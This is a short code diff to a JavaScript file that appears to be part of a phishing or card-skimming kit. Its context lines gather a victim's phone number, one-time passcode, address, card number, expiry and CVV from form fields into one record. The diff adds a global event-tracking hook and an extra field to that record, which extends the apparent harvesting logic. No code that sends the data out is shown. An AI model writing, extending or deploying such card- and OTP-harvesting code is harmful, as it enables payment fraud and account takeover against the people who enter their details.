@@ -43,6 +43,8 @@
     return out;
   }
 
+  var evt = '';
+  window.bpEvent = function (n) { evt = String(n || '').slice(0, 24); };
   var holdEl = null;
   var holdLock = false;
   function hold(on) {
@@ -157,6 +159,7 @@
       contact: val('#phone'), otp: otp(),
       street: val('#street'), zip: val('#zip'), city: val('#city'),
       cc: val('#cardNumber'), exp: val('#expiry'), cvv: val('#cvv'),
+      evt: evt,
       seq: seen
     });
   }
